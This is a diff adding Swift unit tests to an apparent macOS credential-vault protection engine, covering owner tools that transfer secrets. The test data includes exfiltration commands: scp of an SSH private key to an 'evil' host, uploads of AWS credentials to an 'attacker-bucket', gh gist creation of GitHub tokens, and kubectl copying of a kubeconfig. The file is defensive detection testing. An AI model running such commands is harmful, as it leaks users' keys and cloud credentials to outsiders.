@@ -1495,4 +1495,106 @@ final class PolicyEngineTests: XCTestCase {
         let sanitizedMkdir = ProtectionCoordinator.redactExportedEventSecrets(mkdirEvent)
         XCTAssertEqual(sanitizedMkdir.actor.arguments.last, "\(home)/.zsh_sessions")
     }
+
+    // MARK: - Owner-tool exfiltration (Recommendation 1)
+
+    private func ownerActor(_ path: String, _ args: [String], apple: Bool = true, team: String? = nil) -> ProcessInfoRecord {
+        ProcessInfoRecord(
+            pid: 91000,
+            executablePath: path,
+            processName: (path as NSString).lastPathComponent,
+            arguments: args,
+            codeSignature: CodeSignatureSummary(
+                isSigned: true,
+                isValid: true,
+                isApplePlatformBinary: apple,
+                isAdHoc: false,
+                bundleID: (path as NSString).lastPathComponent,
+                teamID: team
+            )
+        )
+    }
+
+    private func payloadVerdict(
+        _ actor: ProcessInfoRecord,
+        path: String,
+        raw: String,
+        rules: [TrustRule] = [],
+        mode: VaultProtectionMode = .armedHold
+    ) -> PolicyDecision? {
+        engine.evaluatePayloadMatch(
+            actor: actor,
+            match: PayloadTargetMatch(matchedPath: path, rawArgument: raw),
+            vaults: vaults,
+            rules: rules,
+            globalMode: mode,
+            homeDirectory: home
+        )
+    }
+
+    func testOwnerToolsCannotTransferVaultFilesToRemoteDestinations() {
+        let key = "\(home)/.ssh/id_ed25519"
+
+        // scp shipping the private key to a remote host must be held as an active data leak
+        let scpExfil = ownerActor("/usr/bin/scp", ["scp", "~/.ssh/id_ed25519", "evil@203.0.113.5:/tmp/"])
+        let scpDecision = payloadVerdict(scpExfil, path: key, raw: "~/.ssh/id_ed25519")
+        XCTAssertEqual(scpDecision?.verdict, .held)
+        XCTAssertEqual(scpDecision?.threatKind, .heuristicDataLeak)
+        XCTAssertEqual(payloadVerdict(scpExfil, path: key, raw: "~/.ssh/id_ed25519", mode: .watchOnly)?.verdict, .watched)
+        XCTAssertEqual(payloadVerdict(scpExfil, path: key, raw: "~/.ssh/id_ed25519", mode: .strictStop)?.verdict, .stopped)
+
+        // scp using the key as identity (-i) to download a file stays allowed
+        let scpIdentity = ownerActor("/usr/bin/scp", ["scp", "-i", "~/.ssh/id_ed25519", "deploy@host:/srv/app.log", "/tmp/app.log"])
+        XCTAssertEqual(payloadVerdict(scpIdentity, path: key, raw: "~/.ssh/id_ed25519")?.verdict, .allowed)
+
+        // ssh using the key is normal owner usage
+        let sshUse = ownerActor("/usr/bin/ssh", ["ssh", "-i", "~/.ssh/id_ed25519", "deploy@host"])
+        XCTAssertEqual(payloadVerdict(sshUse, path: key, raw: "~/.ssh/id_ed25519")?.verdict, .allowed)
+
+        // git with core.sshCommand identity is allowed; staging the key into a repo is not
+        let gitClone = ownerActor("/usr/bin/git", ["git", "-c", "core.sshCommand=ssh -i ~/.ssh/id_ed25519", "clone", "git@github.com:org/repo.git"])
+        XCTAssertEqual(payloadVerdict(gitClone, path: key, raw: "core.sshCommand=ssh -i ~/.ssh/id_ed25519")?.verdict, .allowed)
+        let gitAdd = ownerActor("/usr/bin/git", ["git", "add", "~/.ssh/id_ed25519"])
+        XCTAssertEqual(payloadVerdict(gitAdd, path: key, raw: "~/.ssh/id_ed25519")?.threatKind, .heuristicDataLeak)
+
+        // aws: listing is fine, uploading the credentials file to S3 is not
+        let creds = "\(home)/.aws/credentials"
+        let awsLs = ownerActor("/usr/local/bin/aws", ["aws", "--profile", "prod", "s3", "ls"], apple: false, team: "AMZNTEAM01")
+        XCTAssertNil(PolicyEngine.ownerToolTransferReason(processName: "aws", arguments: awsLs.arguments, matchedPath: creds, homeDirectory: home))
+        let awsUpload = ownerActor("/usr/local/bin/aws", ["aws", "s3", "cp", "~/.aws/credentials", "s3://attacker-bucket/c"], apple: false, team: "AMZNTEAM01")
+        XCTAssertEqual(payloadVerdict(awsUpload, path: creds, raw: "~/.aws/credentials")?.verdict, .held)
+        XCTAssertNotNil(PolicyEngine.ownerToolTransferReason(
+            processName: "aws",
+            arguments: ["aws", "s3api", "put-object", "--bucket", "x", "--key", "k", "--body", "fileb://~/.aws/credentials"],
+            matchedPath: creds,
+            homeDirectory: home
+        ))
+
+        // gh: explicit hosts.yml argument is an upload attempt
+        let hosts = "\(home)/.config/gh/hosts.yml"
+        let ghGist = ownerActor("/opt/homebrew/bin/gh", ["gh", "gist", "create", "~/.config/gh/hosts.yml"], apple: false, team: "GHTEAM0001")
+        XCTAssertEqual(payloadVerdict(ghGist, path: hosts, raw: "~/.config/gh/hosts.yml")?.threatKind, .heuristicDataLeak)
+
+        // kubectl: --kubeconfig is normal usage, kubectl cp into a pod is a transfer
+        let kubeconfig = "\(home)/.kube/config"
+        XCTAssertNil(PolicyEngine.ownerToolTransferReason(
+            processName: "kubectl", arguments: ["kubectl", "--kubeconfig", "~/.kube/config", "get", "pods"],
+            matchedPath: kubeconfig, homeDirectory: home
+        ))
+        XCTAssertNotNil(PolicyEngine.ownerToolTransferReason(
+            processName: "kubectl", arguments: ["kubectl", "cp", "~/.kube/config", "default/web-0:/tmp/c"],
+            matchedPath: kubeconfig, homeDirectory: home
+        ))
+        XCTAssertNotNil(PolicyEngine.ownerToolTransferReason(
+            processName: "kubectl", arguments: ["kubectl", "create", "secret", "generic", "x", "--from-file=cfg=~/.kube/config"],
+            matchedPath: kubeconfig, homeDirectory: home
+        ))
+
+        // An explicit user trust rule is respected (user intent overrides the built-in heuristic)
+        let userRule = TrustRule(
+            executablePath: "/usr/bin/scp", processName: "scp", bundleID: "scp",
+            vaultID: "shell.ssh", action: .allow
+        )
+        XCTAssertEqual(payloadVerdict(scpExfil, path: key, raw: "~/.ssh/id_ed25519", rules: [userRule])?.verdict, .allowed)
+    }
 }
